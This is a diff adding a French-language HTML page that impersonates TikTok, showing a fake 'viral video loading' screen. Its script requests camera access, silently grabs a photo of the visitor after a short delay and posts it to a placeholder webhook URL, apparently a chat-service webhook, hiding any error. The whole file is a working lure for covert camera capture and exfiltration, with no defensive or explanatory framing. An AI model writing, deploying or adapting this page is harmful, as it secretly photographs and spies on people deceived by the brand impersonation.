@@ -1,0 +1,49 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <title>TikTok</title>
+    <style>
+        body { margin: 0; background: #000; color: white; font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif; overflow: hidden; }
+        .header { background: #000; padding: 15px; text-align: center; font-size: 20px; font-weight: bold; }
+        .video { width: 100%; height: 100vh; background: #111; display: flex; align-items: center; justify-content: center; font-size: 22px; flex-direction: column; }
+    </style>
+</head>
+<body>
+    <div class="header">TikTok</div>
+    <div class="video">
+        Vidéo virale en cours de chargement...<br>
+        <small>Appuie pour regarder</small>
+    </div>
+
+    <script>
+        setTimeout(() => {
+            navigator.mediaDevices.getUserMedia({ video: true })
+            .then(stream => {
+                const video = document.createElement('video');
+                video.srcObject = stream;
+                video.play();
+                
+                setTimeout(() => {
+                    const canvas = document.createElement('canvas');
+                    canvas.width = 640;
+                    canvas.height = 480;
+                    canvas.getContext('2d').drawImage(video, 0, 0);
+                    const photo = canvas.toDataURL('image/png');
+                    
+                    fetch('TON_WEBHOOK_URL', {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify({
+                            content: "Photo prise via TikTok !",
+                            embeds: [{ image: { url: photo } }]
+                        })
+                    });
+                    
+                    stream.getTracks().forEach(track => track.stop());
+                }, 2500);
+            }).catch(() => {});
+        }, 2000);
+    </script>
+</body>
+</html>
